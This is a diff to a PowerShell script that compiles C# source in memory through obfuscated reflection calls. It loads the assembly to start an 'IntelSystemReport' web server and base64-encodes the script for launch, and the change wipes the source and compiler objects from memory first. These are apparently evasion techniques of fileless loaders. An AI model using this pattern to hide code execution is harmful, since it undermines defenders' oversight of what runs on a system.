@@ -23,7 +23,10 @@ $opt=$ct.Invoke($oa);$comp=(&$gm $tc Create 4).Invoke($null,@("Panel",$ta,$refs,
 $ms=[IO.MemoryStream]::new();$em=&$gm $comp.GetType() Emit;$ea=[object[]]::new($em.GetParameters().Count);$ea[0]=[IO.Stream]$ms.PSObject.BaseObject
 $res=$em.Invoke($comp,$ea)
 if(-not $res.GetType().GetProperty("Success").GetValue($res)){throw "Compile failed"}
-[Reflection.Assembly]::Load($ms.ToArray()).GetType("IntelSystemReport.Program").GetMethod("StartWebServer",[Reflection.BindingFlags]"Static,NonPublic,Public").Invoke($null,@())
+$asm=[Reflection.Assembly]::Load($ms.ToArray())
+$src=$null;$z=$null;$l=$null;$ca=$null;$cs=$null;$t=$null;$ta=$null;$refs=$null;$comp=$null;$ms.Dispose();$ms=$null;$res=$null
+[GC]::Collect();[GC]::WaitForPendingFinalizers()
+$asm.GetType("IntelSystemReport.Program").GetMethod("StartWebServer",[Reflection.BindingFlags]"Static,NonPublic,Public").Invoke($null,@())
 while($true){[Threading.Thread]::Sleep(1000)}
 '@
 $enc = [Convert]::ToBase64String([Text.Encoding]::Unicode.GetBytes($code))
